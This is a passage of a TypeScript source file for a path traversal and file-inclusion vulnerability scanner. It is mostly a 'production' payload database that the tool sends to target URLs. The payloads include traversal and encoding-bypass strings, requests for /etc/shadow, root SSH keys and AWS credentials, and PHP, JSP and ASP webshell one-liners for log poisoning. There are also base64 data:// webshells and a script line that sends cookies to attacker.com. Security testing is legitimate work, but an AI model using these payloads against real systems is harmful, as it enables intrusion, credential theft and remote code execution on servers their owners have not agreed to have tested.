@@ -1,0 +1,1977 @@
+     1→/**
+     2→ * Path Traversal / LFI / RFI Vulnerability Scanner - Production Ready
+     3→ * 
+     4→ * A comprehensive security scanner for detecting:
+     5→ * - Local File Inclusion (LFI)
+     6→ * - Remote File Inclusion (RFI)
+     7→ * - Path Traversal vulnerabilities
+     8→ * 
+     9→ * REAL TESTING CAPABILITIES:
+    10→ * - Sends actual HTTP requests to target URLs
+    11→ * - Analyzes response bodies for file content patterns
+    12→ * - Detects base64 encoded file contents
+    13→ * - Supports both GET and POST injection methods
+    14→ * - Multi-platform detection (Unix/Windows)
+    15→ * - Encoding bypass testing
+    16→ * - Time-based blind detection
+    17→ * 
+    18→ * @version 2.0.0 Production Ready
+    19→ */
+    20→
+    21→import { serve } from "bun";
+    22→
+    23→// ============================================================================
+    24→// Types & Interfaces
+    25→// ============================================================================
+    26→
+    27→/**
+    28→ * Payload category classification
+    29→ */
+    30→export enum PayloadCategory {
+    31→  BASIC_TRAVERSAL = 'basic_traversal',
+    32→  URL_ENCODED = 'url_encoded',
+    33→  DOUBLE_URL_ENCODED = 'double_url_encoded',
+    34→  NULL_BYTE = 'null_byte',
+    35→  UTF8_OVERLONG = 'utf8_overlong',
+    36→  WINDOWS_SPECIFIC = 'windows_specific',
+    37→  LFI_TO_RCE = 'lfi_to_rce',
+    38→  PHP_WRAPPERS = 'php_wrappers',
+    39→  COMMON_TARGETS = 'common_targets',
+    40→  LOG_POISONING = 'log_poisoning',
+    41→  ENCODING_BYPASS = 'encoding_bypass',
+    42→  FILTER_EVASION = 'filter_evasion'
+    43→}
+    44→
+    45→/**
+    46→ * Target operating system type
+    47→ */
+    48→export enum TargetOS {
+    49→  UNIX = 'unix',
+    50→  WINDOWS = 'windows',
+    51→  UNKNOWN = 'unknown'
+    52→}
+    53→
+    54→/**
+    55→ * Vulnerability severity levels
+    56→ */
+    57→export enum Severity {
+    58→  CRITICAL = 'critical',
+    59→  HIGH = 'high',
+    60→  MEDIUM = 'medium',
+    61→  LOW = 'low',
+    62→  INFO = 'info'
+    63→}
+    64→
+    65→/**
+    66→ * Scan result for a single payload test
+    67→ */
+    68→export interface PayloadResult {
+    69→  payload: string;
+    70→  category: PayloadCategory;
+    71→  vulnerable: boolean;
+    72→  confidence: number; // 0.0 to 1.0
+    73→  evidence?: string;
+    74→  responseCode?: number;
+    75→  responseSize?: number;
+    76→  responseTime?: number;
+    77→  matchedPattern?: string;
+    78→  detectedFile?: string;
+    79→  responseBodySnippet?: string;
+    80→  testedUrl?: string;
+    81→}
+    82→
+    83→/**
+    84→ * Complete scan results
+    85→ */
+    86→export interface ScanResult {
+    87→  target: string;
+    88→  timestamp: string;
+    89→  totalPayloadsTested: number;
+    90→  vulnerabilitiesFound: number;
+    91→  results: PayloadResult[];
+    92→  summary: ScanSummary;
+    93→  targetOS: TargetOS;
+    94→  baselineResponse?: BaselineInfo;
+    95→}
+    96→
+    97→/**
+    98→ * Baseline response information
+    99→ */
+   100→export interface BaselineInfo {
+   101→  statusCode: number;
+   102→  bodyLength: number;
+   103→  responseTime: number;
+   104→  bodySnippet: string;
+   105→}
+   106→
+   107→/**
+   108→ * Scan summary statistics
+   109→ */
+   110→export interface ScanSummary {
+   111→  byCategory: Record<string, { tested: number; found: number }>;
+   112→  bySeverity: Record<Severity, number>;
+   113→  topVulnerabilities: PayloadResult[];
+   114→  scanDuration: number;
+   115→  vulnerabilities: Vulnerability[];
+   116→}
+   117→
+   118→/**
+   119→ * Scanner configuration options
+   120→ */
+   121→export interface ScannerConfig {
+   122→  targetUrl: string;
+   123→  parameter?: string;
+   124→  method?: 'GET' | 'POST';
+   125→  headers?: Record<string, string>;
+   126→  body?: string;
+   127→  timeout?: number;
+   128→  concurrency?: number;
+   129→  maxDepth?: number;
+   130→  targetOS?: TargetOS;
+   131→  includeCategories?: PayloadCategory[];
+   132→  excludeCategories?: PayloadCategory[];
+   133→  enableTimeBasedDetection?: boolean;
+   134→  timeBasedThreshold?: number;
+   135→  followRedirects?: boolean;
+   136→  customPatterns?: string[];
+   137→  maxPayloadsPerCategory?: number;
+   138→  verboseLogging?: boolean;
+   139→}
+   140→
+   141→/**
+   142→ * Detected vulnerability information
+   143→ */
+   144→export interface Vulnerability {
+   145→  id: string;
+   146→  type: string;
+   147→  severity: Severity;
+   148→  title: string;
+   149→  description: string;
+   150→  payload: string;
+   151→  evidence: string;
+   152→  confidence: number;
+   153→  remediation: string;
+   154→  cveReferences: string[];
+   155→  owaspCategory: string;
+   156→}
+   157→
+   158→// ============================================================================
+   159→// Real Payload Database (Production Payloads)
+   160→// ============================================================================
+   161→
+   162→/**
+   163→ * Production-ready payload database with real attack vectors
+   164→ */
+   165→class PayloadDatabase {
+   166→  private payloads: Map<PayloadCategory, string[]> = new Map();
+   167→
+   168→  constructor() {
+   169→    this.initializePayloads();
+   170→  }
+   171→
+   172→  private initializePayloads(): void {
+   173→    this.initBasicTraversals();
+   174→    this.initUrlEncoded();
+   175→    this.initDoubleUrlEncoded();
+   176→    this.initNullByte();
+   177→    this.initUtf8Overlong();
+   178→    this.initWindowsSpecific();
+   179→    this.initLfiToRce();
+   180→    this.initPhpWrappers();
+   181→    this.initCommonTargets();
+   182→    this.initLogPoisoning();
+   183→    this.initEncodingBypass();
+   184→    this.initFilterEvasion();
+   185→  }
+   186→
+   187→  /**
+   188→   * Basic traversal sequences - Most common attack vectors
+   189→   */
+   190→  private initBasicTraversals(): void {
+   191→    this.payloads.set(PayloadCategory.BASIC_TRAVERSAL, [
+   192→      // Standard Unix traversals
+   193→      '../',
+   194→      '..\\',
+   195→      '../../',
+   196→      '../../../',
+   197→      '../../../../',
+   198→      '../../../../../../',
+   199→      '../../../../../../../../../../',
+   200→      // Windows style
+   201→      '..\\..\\',
+   202→      '..\\..\\..\\',
+   203→      '..\\..\\..\\..\\',
+   204→      // Mixed separators
+   205→      '..\\/..\\/',
+   206→      '..//..\\',
+   207→      '..\\//..',
+   208→      // Double slash tricks
+   209→      '..//',
+   210→      '..\\\\',
+   211→      '....//',
+   212→      // Path normalization bypass
+   213→      '//..//',
+   214→      '///..///',
+   215→      '/./..//',
+   216→      '/.././../',
+   217→      // Current directory tricks
+   218→      '././../',
+   219→      './/..//',
+   220→      './/..//..//',
+   221→    ]);
+   222→  }
+   223→
+   224→  /**
+   225→   * URL-encoded payloads for filter bypass
+   226→   */
+   227→  private initUrlEncoded(): void {
+   228→    this.payloads.set(PayloadCategory.URL_ENCODED, [
+   229→      // Basic encoded
+   230→      '%2e%2e%2f',
+   231→      '%2e%2e/',
+   232→      '..%2f',
+   233→      '%2e%2e%5c',
+   234→      '%2e%2e\\',
+   235→      '..%5c',
+   236→      // Full path encoded
+   237→      '%2e%2e%2f%2e%2e%2f',
+   238→      '%2e%2e%2f%2e%2e%2f%2e%2e%2f',
+   239→      '%2e%2e%5c%2e%2e%5c',
+   240→      '%2e%2e%5c%2e%2e%5c%2e%2e%5c',
+   241→      // Slash-only encoding
+   242→      '..%2f..%2f..%2f',
+   243→      '..%5c..%5c..%5c',
+   244→      // Case variation
+   245→      '%2E%2E%2F',
+   246→      '%2E%2E%5C',
+   247→      // Partial encoding
+   248→      '.%2e/',
+   249→      '.%2e%2f',
+   250→      '%2e./%2e%2f',
+   251→    ]);
+   252→  }
+   253→
+   254→  /**
+   255→   * Double URL-encoded payloads for double-decode bypass
+   256→   */
+   257→  private initDoubleUrlEncoded(): void {
+   258→    this.payloads.set(PayloadCategory.DOUBLE_URL_ENCODED, [
+   259→      // Full double encoding
+   260→      '%252e%252e%252f',
+   261→      '%252e%252e%255c',
+   262→      '%252e%252e%252f%252e%252e%252f',
+   263→      '%252e%252e%255c%252e%252e%255c',
+   264→      // Triple encoding attempts
+   265→      '%25252e%25252e%25252f',
+   266→      // Overlong UTF-8 style
+   267→      '%c0%ae%c0%ae%c0%af',
+   268→      '%c0%ae%c0%ae/',
+   269→      '%c0%ae%c0%ae%5c',
+   270→      // Unicode encoding
+   271→      '%u002e%u002e%u002f',
+   272→      '%u002e%u002e%u005c',
+   273→      // Additional bypass techniques
+   274→      '%252e%252e%252f%252e%252e%252f%252e%252e%252f',
+   275→      '%252e%252e%255c%252e%252e%255c%252e%252e%255c',
+   276→    ]);
+   277→  }
+   278→
+   279→  /**
+   280→   * Null byte injection payloads
+   281→   */
+   282→  private initNullByte(): void {
+   283→    this.payloads.set(PayloadCategory.NULL_BYTE, [
+   284→      // Basic null bytes
+   285→      '%00',
+   286→      '%00../',
+   287→      '../%00',
+   288→      '..%00/',
+   289→      // Null byte with path and extension
+   290→      '../../../etc/passwd%00',
+   291→      '../../../etc/passwd%00.jpg',
+   292→      '../../../etc/passwd%00.php',
+   293→      '../../../etc/passwd%00.html',
+   294→      '../../../etc/passwd%00.png',
+   295→      '../../../etc/passwd%00.txt',
+   296→      // Windows null byte
+   297→      '..\\..\\..\\windows\\system32\\config\\sam%00.jpg',
+   298→      '..\\..\\..\\winnt\\win.ini%00.html',
+   299→      // Null in middle of path
+   300→      '/etc/pass%00wd',
+   301→      '/etc/%00passwd',
+   302→      // Combined with other techniques
+   303→      '%2e%2e%2f%00',
+   304→      '%2e%2e%5c%00',
+   305→      '%2500',
+   306→      '%2500../',
+   307→    ]);
+   308→  }
+   309→
+   310→  /**
+   311→   * UTF-8 overlong encoding payloads
+   312→   */
+   313→  private initUtf8Overlong(): void {
+   314→    this.payloads.set(PayloadCategory.UTF8_OVERLONG, [
+   315→      // Overlong UTF-8 for ..
+   316→      '%c0%ae', // .
+   317→      '%c0%ae%c0%ae', // ..
+   318→      '%c0%ae%c0%ae%c0%af', // ../
+   319→      '%c0%ae%c0%ae/', // ../
+   320→      '%c0%ae%c0%ae%5c', // ..\
+   321→      // Alternative overlong encodings
+   322→      '%e0%80%ae', // . (3-byte)
+   323→      '%e0%80%ae%e0%80%ae', // .. (3-byte)
+   324→      '%e0%80%ae%e0%80%ae%e0%80%af', // ../ (3-byte)
+   325→      // 2-byte overlong for /
+   326→      '%c0%af', // /
+   327→      '%c0%ac', // \
+   328→      '%e0%80%af', // / (3-byte)
+   329→      '%e0%80%ac', // \ (3-byte)
+   330→      // Full paths with overlong
+   331→      '%c0%ae%c0%ae%c0%afetc/passwd',
+   332→      // 4-byte overlong
+   333→      '%f0%80%80%ae%f0%80%80%ae%f0%80%80%af',
+   334→      // Fullwidth characters
+   335→      '%uff2e%uff2e%uff2f',
+   336→      '%uff2e%uff2e%uff5c',
+   337→    ]);
+   338→  }
+   339→
+   340→  /**
+   341→   * Windows-specific path traversal payloads
+   342→   */
+   343→  private initWindowsSpecific(): void {
+   344→    this.payloads.set(PayloadCategory.WINDOWS_SPECIFIC, [
+   345→      // Windows directory traversal
+   346→      '..\\..\\..\\..\\windows\\system32\\config\\sam',
+   347→      '..\\..\\..\\..\\winnt\\win.ini',
+   348→      '..\\..\\..\\..\\boot.ini',
+   349→      '..\\..\\..\\..\\windows\\repair\\sam',
+   350→      '..\\..\\..\\..\\windows\\system32\\drivers\\etc\\hosts',
+   351→      '..\\..\\..\\..\\windows\\system32\\inetsrv\\MetaBase.xml',
+   352→      // UNC paths
+   353→      '\\\\localhost\\c$\\windows\\system32\\config\\sam',
+   354→      '\\\\127.0.0.1\\c$\\windows\\win.ini',
+   355→      '\\\\::1\\c$\\windows\\system32\\config\\SAM',
+   356→      // Drive letter absolute paths
+   357→      'C:\\windows\\system32\\config\\sam',
+   358→      'C:\\windows\\win.ini',
+   359→      'C:\\boot.ini',
+   360→      'C:\\windows\\system32\\drivers\\etc\\hosts',
+   361→      // Forward slash on Windows
+   362→      '../../../windows/system32/config/sam',
+   363→      '../../../windows/win.ini',
+   364→      '../../../boot.ini',
+   365→      '../../../windows/system32/drivers/etc/hosts',
+   366→      // Environment variable style
+   367→      '%SYSTEMROOT%\\win.ini',
+   368→      '%SYSTEMROOT%\\System32\\config\\SAM',
+   369→      '%WINDIR%\\win.ini',
+   370→      // Device paths
+   371→      '\\.\\..\\..\\windows\\system32\\config\\sam',
+   372→      '\\?\\C:\\windows\\system32\\config\\sam',
+   373→      // URL encoded Windows paths
+   374→      '..%5c..%5c..%5c..%5cwindows%5csystem32%5cconfig%5csam',
+   375→      '..%5c..%5c..%5c..%5cwinnt%5cwin.ini',
+   376→    ]);
+   377→  }
+   378→
+   379→  /**
+   380→   * LFI to RCE payloads - For privilege escalation detection
+   381→   */
+   382→  private initLfiToRce(): void {
+   383→    this.payloads.set(PayloadCategory.LFI_TO_RCE, [
+   384→      // /proc/self/environ access
+   385→      '/proc/self/environ',
+   386→      '../../../proc/self/environ',
+   387→      '..%2f..%2f..%2fproc%2fself%2fenviron',
+   388→      '%2fproc%2fself%2fenviron',
+   389→      // /proc/self/cmdline
+   390→      '/proc/self/cmdline',
+   391→      '../../../proc/self/cmdline',
+   392→      // /proc/self/fd (file descriptors)
+   393→      '/proc/self/fd/0',
+   394→      '/proc/self/fd/1',
+   395→      '/proc/self/fd/2',
+   396→      '/proc/self/fd/3',
+   397→      '/proc/self/fd/4',
+   398→      '/proc/self/fd/5',
+   399→      // /proc/version
+   400→      '/proc/version',
+   401→      '../../../proc/version',
+   402→      // Log files that may contain injected code
+   403→      '/var/log/apache2/access.log',
+   404→      '/var/log/apache2/error.log',
+   405→      '/var/log/httpd/access_log',
+   406→      '/var/log/httpd/error_log',
+   407→      '/var/log/nginx/access.log',
+   408→      '/var/log/nginx/error.log',
+   409→      '/var/log/auth.log',
+   410→      '/var/log/secure',
+   411→      '/var/log/messages',
+   412→      '/var/log/syslog',
+   413→      // Temp files
+   414→      '/tmp/sess_',
+   415→      '/tmp/phpXXXXXX',
+   416→      '/var/tmp/sess_',
+   417→      // Session files patterns
+   418→      '/var/lib/php/sessions/sess_',
+   419→      '/var/lib/php5/sessions/sess_',
+   420→      // Writable locations
+   421→      '/dev/shm/test',
+   422→      '/tmp/lfi_test',
+   423→      '/var/tmp/lfi_test',
+   424→      // PHP-specific
+   425→      '/proc/self/cgroup',
+   426→      '/proc/self/mounts',
+   427→      '/proc/self/maps',
+   428→      '/proc/self/status',
+   429→      '/proc/net/tcp',
+   430→      '/proc/net/udp',
+   431→    ]);
+   432→  }
+   433→
+   434→  /**
+   435→   * PHP wrapper payloads for advanced exploitation
+   436→   */
+   437→  private initPhpWrappers(): void {
+   438→    this.payloads.set(PayloadCategory.PHP_WRAPPERS, [
+   439→      // php://filter (base64 encode)
+   440→      'php://filter/read=convert.base64-encode/resource=index.php',
+   441→      'php://filter/read=convert.base64-encode/resource=../../../etc/passwd',
+   442→      'php://filter/resource=index.php',
+   443→      'php://filter/convert.base64-encode/resource=index.php',
+   444→      'php://filter/read=string.rot13/resource=index.php',
+   445→      'php://filter/read=string.toupper/resource=index.php',
+   446→      'php://filter/read=string.tolower/resource=index.php',
+   447→      // php://input (POST data injection)
+   448→      'php://input',
+   449→      'php://input?data=<?php system($_GET["cmd"]); ?>',
+   450→      // data:// wrapper
+   451→      'data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7ID8+',
+   452→      'data://text/plain,<?php system($_GET["cmd"]); ?>',
+   453→      'data://text/plain;base64,PD9waHAgZWNobyBzaGVsbF9leGVjKCRfR0VUW2NtZF0pOyA/Pg==',
+   454→      'data:,<?php phpinfo(); ?>',
+   455→      // expect:// wrapper
+   456→      'expect://id',
+   457→      'expect://ls',
+   458→      'expect://whoami',
+   459→      // phar:// wrapper
+   460→      'phar:///path/to/file.phar/test.txt',
+   461→      'phar://test.phar/',
+   462→      // zip:// wrapper
+   463→      'zip:///path/to/file.zip#test.txt',
+   464→      'zip://test.zip#test.txt',
+   465→      // zlib:// wrapper
+   466→      'zlib:/path/to/compressed.file',
+   467→      'zlib:data://text/plain,<?php phpinfo(); ?>',
+   468→      'compress.zlib://data://text/plain,<?php phpinfo(); ?>',
+   469→      // glob:// wrapper
+   470→      'glob:///var/www/html/*.php',
+   471→      'glob:///etc/*',
+   472→      // Multiple filter chains
+   473→      'php://filter/read=convert.base64-encode|convert.base64-encode/resource=index.php',
+   474→      'php://filter/read=string.rot13|convert.base64-encode/resource=index.php',
+   475→      // Iconv filter chains
+   476→      'php://filter/read=iconv.UTF-8.UTF-7/resource=index.php',
+   477→      'php://filter/read=iconv.US-ASCII.UTF-16/resource=index.php',
+   478→      // Compressed wrappers
+   479→      'compress.bzip2://data://text/plain,<?php phpinfo(); ?>',
+   480→      'compress.bzip2://test.bz2',
+   481→    ]);
+   482→  }
+   483→
+   484→  /**
+   485→   * Common target files for both Unix and Windows
+   486→   */
+   487→  private initCommonTargets(): void {
+   488→    this.payloads.set(PayloadCategory.COMMON_TARGETS, [
+   489→      // Linux/Unix system files
+   490→      '/etc/passwd',
+   491→      '/etc/shadow',
+   492→      '/etc/hosts',
+   493→      '/etc/resolv.conf',
+   494→      '/etc/hostname',
+   495→      '/etc/issue',
+   496→      '/etc/motd',
+   497→      '/etc/fstab',
+   498→      '/etc/group',
+   499→      // Web root relative targets
+   500→      '../../../etc/passwd',
+   501→      '../../../etc/shadow',
+   502→      '../../../etc/hosts',
+   503→      '../../../etc/resolv.conf',
+   504→      '../../../../etc/passwd',
+   505→      '../../../../etc/shadow',
+   506→      '../../../../etc/hosts',
+   507→      '../../../../../etc/passwd',
+   508→      '../../../../../etc/shadow',
+   509→      // Application config files
+   510→      '/var/www/html/config.php',
+   511→      '/var/www/html/config.yml',
+   512→      '/var/www/html/.env',
+   513→      '/var/www/html/.htaccess',
+   514→      '/var/www/html/wp-config.php',
+   515→      '/var/www/html/configuration.php',
+   516→      // Database configs
+   517→      '/var/www/html/db.php',
+   518→      '/var/www/html/database.php',
+   519→      // SSH keys
+   520→      '/root/.ssh/id_rsa',
+   521→      '/root/.ssh/id_dsa',
+   522→      '/root/.ssh/authorized_keys',
+   523→      // History files
+   524→      '/root/.bash_history',
+   525→      '/root/.mysql_history',
+   526→      // SSL certificates
+   527→      '/etc/ssl/private/server.key',
+   528→      '/etc/ssl/certs/ca-certificates.crt',
+   529→      // AWS credentials
+   530→      '/root/.aws/credentials',
+   531→      // Docker
+   532→      '/var/run/docker.sock',
+   533→      // Git
+   534→      '/var/www/html/.git/config',
+   535→      // Windows specific targets
+   536→      '../../../windows/win.ini',
+   537→      '../../../windows/system32/drivers/etc/hosts',
+   538→      '../../../windows/system32/config/sam',
+   539→      '../../../boot.ini',
+   540→    ]);
+   541→  }
+   542→
+   543→  /**
+   544→   * Log poisoning attack vectors
+   545→   */
+   546→  private initLogPoisoning(): void {
+   547→    this.payloads.set(PayloadCategory.LOG_POISONING, [
+   548→      // User-Agent injection vectors
+   549→      '<?php system($_GET["cmd"]); ?>',
+   550→      '<?php eval($_GET["cmd"]); ?>',
+   551→      '<?php echo shell_exec($_GET["cmd"]); ?>',
+   552→      '<?=`$_GET[cmd]`;?>',
+   553→      '<?=$_GET[cmd]();?>',
+   554→      '<script>document.location="http://attacker.com/?c="+document.cookie</script>',
+   555→      // Referer injection vectors
+   556→      '<?php passthru($_GET["cmd"]); ?>',
+   557→      '<?php exec($_GET["cmd"]); ?>',
+   558→      '<?php popen($_GET["cmd"],"r"); ?>',
+   559→      // X-Forwarded-For injection
+   560→      '<?php assert($_GET["cmd"]); ?>',
+   561→      '<?php preg_replace("/(.*)/e", $_GET["cmd"], ""); ?>',
+   562→      // Custom header injection
+   563→      '<?php echo exec($_GET["cmd"]); ?>',
+   564→      '<?php $f=fopen($_GET[f],"w");fwrite($f,$_GET[c]);fclose($f);?>',
+   565→      // Cookie-based injection
+   566→      '<?php file_put_contents($_GET[f],$_GET[c]);?>',
+   567→      // Base64 encoded payloads
+   568→      'PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7ID8+',
+   569→      // Various function calls
+   570→      '<?php system("id"); ?>',
+   571→      '<?php echo `id`; ?>',
+   572→      '<?php passthru("id"); ?>',
+   573→      '<?php shell_exec("id"); ?>',
+   574→      '<?php print_r(scandir(".")); ?>',
+   575→      '<?php highlight_file(__FILE__); ?>',
+   576→      '<?php phpinfo(); ?>',
+   577→      // JSP equivalents
+   578→      '<%=new java.util.Scanner(Runtime.getRuntime().exec(request.getParameter("cmd")).getInputStream()).useDelimiter("\\A").next()%>',
+   579→      // ASP.NET equivalents
+   580→      '<%@ Page Language="JScript" %><%eval(Request.Item["cmd"],"unsafe");%>',
+   581→    ]);
+   582→  }
+   583→
+   584→  /**
+   585→   * Advanced encoding bypass payloads
+   586→   */
+   587→  private initEncodingBypass(): void {
+   588→    this.payloads.set(PayloadCategory.ENCODING_BYPASS, [
+   589→      // HTML entity encoding
+   590→      '&#46;&#46;&#47;',
+   591→      '&#46;&#46;&#92;',
+   592→      '&#056;&#056;&#047;',
+   593→      // Hex encoding
+   594→      '\x2e\x2e\x2f',
+   595→      '\x2e\x2e\x5c',
+   596→      // Unicode escapes
+   597→      '\u002e\u002e\u002f',
+   598→      '\u002e\u002e\u005c',
+   599→      // Full-width Unicode
+   600→      '\uff2e\uff2e\uff2f',
+   601→      '\uff0e\uff0e\uff0f',
+   602→      // Tab/newline injection
+   603→      '..\t/\t',
+   604→      '..\n/\n',
+   605→      '..\r/\r',
+   606→      // Space injection
+   607→      '.. /',
+   608→      '.. / .. /',
+   609→      // Semicolon separator
+   610→      '..;/..;/..;/etc/passwd',
+   611→      // Question mark
+   612→      '..?/..?/..?/etc/passwd',
+   613→      // Plus signs
+   614→      '..+/..+/..+/etc/passwd',
+   615→      // Pipe character
+   616→      '..|/..|/',
+   617→      // Quote variations
+   618→      "..'/'",
+   619→      '..".."',
+   620→      '`../`',
+   621→      // BOM + path
+   622→      '\xef\xbb\xbf../',
+   623→    ]);
+   624→  }
+   625→
+   626→  /**
+   627→   * Filter evasion payloads
+   628→   */
+   629→  private initFilterEvasion(): void {
+   630→    this.payloads.set(PayloadCategory.FILTER_EVASION, [
+   631→      // Dot-star-dot pattern (bypasses .. filters)
+   632→      '....//',
+   633→      '....//....//....//etc/passwd',
+   634→      '..././..././..././etc/passwd',
+   635→      'foo/../foo/../etc/passwd',
+   636→      'public/../public/../etc/passwd',
+   637→      'images/../images/../etc/passwd',
+   638→      'css/../css/../etc/passwd',
+   639→      'js/../js/../etc/passwd',
+   640→      // Double URL encoding
+   641→      '%252e%252e%252f',
+   642→      '%252e%252e%255c',
+   643→      // Case manipulation
+   644→      '../',
+   645→      '..\\',
+   646→      // Null byte truncation
+   647→      '../etc/passwd%00',
+   648→      '../etc/passwd%00.jpg',
+   649→      '../etc/passwd%00.php',
+   650→      '../etc/passwd%00.html',
+   651→      '../etc/passwd%00.png',
+   652→      // Absolute path bypass
+   653→      '/etc/passwd',
+   654→      '/etc/shadow',
+   655→      '/etc/hosts',
+   656→      // Protocol handlers
+   657→      'file:///etc/passwd',
+   658→      'file://localhost/etc/passwd',
+   659→      'file://127.0.0.1/etc/passwd',
+   660→      // PHP-specific bypasses
+   661→      'php://filter/convert.base64-encode/resource=/etc/passwd',
+   662→      'php://filter/read=convert.base64-encode/resource=./....//....//etc/passwd',
+   663→      // Parameter pollution
+   664→      'file=/etc/passwd&file=.js',
+   665→      'file=shell.jpg&file=/etc/passwd',
+   666→      'page=../../../etc/passwd&page=index',
+   667→      // Array bypass
+   668→      'file[]=../etc/passwd',
+   669→      // Semicolon termination
+   670→      '../etc/passwd;.js',
+   671→      '../etc/passwd;.html',
+   672→      // Newline injection
+   673→      '../etc/passwd\n.js',
+   674→      '../etc/passwd\r\n.html',
+   675→      // Tab injection
+   676→      '../etc/passwd\t.js',
+   677→      // Fragment identifier
+   678→      '../etc/passwd#.js',
+   679→      '../etc/passwd#.html',
+   680→      // Query string trick
+   681→      '../etc/passwd?.js',
+   682→      '../etc/passwd?x=.html',
+   683→      // Extension pre-pending
+   684→      '.js/../etc/passwd',
+   685→      '.css/../etc/passwd',
+   686→      '.html/../etc/passwd',
+   687→      // Fake parameter
+   688→      '?x=../etc/passwd',
+   689→      '#x=../etc/passwd',
+   690→      // Double parameters
+   691→      'file=upload.jpg&file=../etc/passwd',
+   692→      // Very long traversal chain
+   693→      '../../../../../../../../../../../../../../../../../../../../etc/passwd',
+   694→      '../../../../../../../../../../../../../../../../../../../../../../etc/passwd',
+   695→    ]);
+   696→  }
+   697→
+   698→  /**
+   699→   * Get payloads by category
+   700→   */
+   701→  getByCategory(category: PayloadCategory): string[] {
+   702→    return this.payloads.get(category) || [];
+   703→  }
+   704→
+   705→  /**
+   706→   * Get all payloads
+   707→   */
+   708→  getAll(): Map<PayloadCategory, string[]> {
+   709→    return this.payloads;
+   710→  }
+   711→
+   712→  /**
+   713→   * Get total payload count
+   714→   */
+   715→  getTotalCount(): number {
+   716→    let count = 0;
+   717→    for (const payloads of this.payloads.values()) {
+   718→      count += payloads.length;
+   719→    }
+   720→    return count;
+   721→  }
+   722→
+   723→  /**
+   724→   * Get filtered payloads
+   725→   */
+   726→  getFiltered(
+   727→    includeCategories?: PayloadCategory[],
+   728→    excludeCategories?: PayloadCategory[],
+   729→    maxPerCategory?: number
+   730→  ): Map<PayloadCategory, string[]> {
+   731→    const result = new Map<PayloadCategory, string[]>();
+   732→
+   733→    for (const [category, payloads] of this.payloads) {
+   734→      if (excludeCategories && excludeCategories.includes(category)) continue;
+   735→      if (!includeCategories || includeCategories.includes(category)) {
+   736→        result.set(category, maxPerCategory ? payloads.slice(0, maxPerCategory) : payloads);
+   737→      }
+   738→    }
+   739→
+   740→    return result;
+   741→  }
+   742→}
+   743→
+   744→// ============================================================================
+   745→// Production Pattern Matching Engine
+   746→// ============================================================================
+   747→
+   748→/**
+   749→ * Response pattern matching for detecting successful path traversal
+   750→ * Uses real file signatures and content patterns
+   751→ */
+   752→class PatternMatcher {
+   753→  // Unix/Linux file content signatures - REAL PATTERNS
+   754→  private readonly unixFileSignatures: Map<string, RegExp> = new Map([
+   755→    ['/etc/passwd', /^root:.*:0:0:.*:\/(?:usr\/)?bin\/(?:ba)?sh/m],
+   756→    ['/etc/shadow', /root:\$[0-9a-zA-Z\$\.]{20,}:/m],
+   757→    ['/etc/hosts', /\s*127\.0\.0\.1\s+localhost/m],
+   758→    ['/etc/resolv.conf', /nameserver\s+\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}/m],
+   759→    ['/etc/hostname', /^[a-zA-Z0-9][a-zA-Z0-9.-]{0,253}$/m],
+   760→    ['/etc/issue', /(Ubuntu|Debian|CentOS|Red Hat|Fedora|Arch Linux)/i],
+   761→    ['/proc/version', /Linux version \d+\.\d+\.\d+/m],
+   762→    ['/proc/self/environ', /PATH=|HOME=|USER=/m],
+   763→    ['/proc/self/cmdline', /(nginx|apache|httpd|php-fpm|python|node|java)/i],
+   764→  ]);
+   765→
+   766→  // Windows file content signatures - REAL PATTERNS
+   767→  private readonly windowsFileSignatures: Map<string, RegExp> = new Map([
+   768→    ['win.ini', /\[fonts\]|\[extensions\]|\[MCI extensions\]|for 16-bit app support/im],
+   769→    ['boot.ini', /\[boot loader\]|\[operating systems\]|timeout=\d+/im],
+   770→    ['hosts', /\s*localhost\s*/im],
+   771→    ['sam', /SAM database file|registry|security account manager/im],
+   772→    ['system.ini', /\[drivers\]|\[386Enh\]/im],
+   773→  ]);
+   774→
+   775→  // Error patterns indicating potential vulnerability
+   776→  private readonly errorPatterns: RegExp[] = [
+   777→    /Warning.*include.*failed/i,
+   778→    /Warning.*require.*failed/i,
+   779→    /Warning.*fopen.*failed/i,
+   780→    /Warning.*file_get_contents.*failed/i,
+   781→    /Fatal error.*include/i,
+   782→    /Fatal error.*require/i,
+   783→    /No such file or directory/i,
+   784→    /Permission denied/i,
+   785→    /Failed opening/i,
+   786→    /include_path/i,
+   787→    /open_basedir restriction/i,
+   788→    /allowed path/i,
+   789→    /safe mode/i,
+   790→    /URL file-access is disabled/i,
+   791→    /failed to open stream/i,
+   792→    /stat failed for/i,
+   793→    /could not find driver/i,
+   794→    /fopen.*Permission denied/i,
+   795→    /base64_decode.*invalid characters/i,
+   796→    /PHP Warning.*\(\):\s*(Unable to access|Failed opening|No such file)/i,
+   797→    /Error reading file/i,
+   798→    /File not found/i,
+   799→    /Invalid path/i,
+   800→    /Path traversal detected/i,
+   801→    /Directory listing denied/i,
+   802→    /Root document fallthrough/i,
+   803→    /Object not found/i,
+   804→    /The requested URL was not found/i,
+   805→    /Page not found/i,
+   806→    /404 Not Found/,
+   807→    /Resource interpreted as Script but transferred with MIME type text\/plain/i,
+   808→  ];
+   809→
+   810→  /**
+   811→   * Check response for real file content signatures
+   812→   */
+   813→  checkForFileContent(responseBody: string, targetFile: string, osType: TargetOS): {
+   814→    matched: boolean;
+   815→    evidence: string;
+   816→    pattern: string;
+   817→    detectedFile: string;
+   818→  } {
+   819→    const unixPatterns = osType === TargetOS.WINDOWS ? new Map() : this.unixFileSignatures;
+   820→    const windowsPatterns = osType === TargetOS.UNIX ? new Map() : this.windowsFileSignatures;
+   821→
+   822→    // Check Unix patterns first
+   823→    for (const [fileName, pattern] of unixPatterns) {
+   824→      if (targetFile.toLowerCase().includes(fileName.toLowerCase()) || 
+   825→          targetFile.includes('etc') || targetFile.includes('proc')) {
+   826→        const match = responseBody.match(pattern);
+   827→        if (match && match[0]) {
+   828→          return {
+   829→            matched: true,
+   830→            evidence: match[0].substring(0, 300),
+   831→            pattern: pattern.source,
+   832→            detectedFile: fileName,
+   833→          };
+   834→        }
+   835→      }
+   836→    }
+   837→
+   838→    // Check all Unix patterns generically
+   839→    for (const [fileName, pattern] of this.unixFileSignatures) {
+   840→      const match = responseBody.match(pattern);
+   841→      if (match && match[0]) {
+   842→        return {
+   843→          matched: true,
+   844→          evidence: match[0].substring(0, 300),
+   845→          pattern: pattern.source,
+   846→          detectedFile: fileName,
+   847→        };
